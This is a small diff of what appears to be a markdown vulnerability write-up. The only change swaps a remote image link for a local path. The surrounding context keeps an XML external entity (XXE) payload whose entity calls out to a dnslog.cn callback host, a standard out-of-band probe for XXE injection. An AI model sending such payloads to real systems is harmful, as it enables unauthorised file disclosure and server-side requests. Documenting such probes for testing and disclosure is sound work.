@@ -26,4 +26,4 @@ Accept-Encoding: gzip
 <!DOCTYPE r [<!ELEMENT r ANY ><!ENTITY xxe SYSTEM "http://jbiag2.dnslog.cn/mt">]><r><a>&xxe;</a ></r>
 ```
 
-![image-20240521200556542](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202405212005621.png)
+![image-20240521200556542](images/WYhcR202405212005621.png)
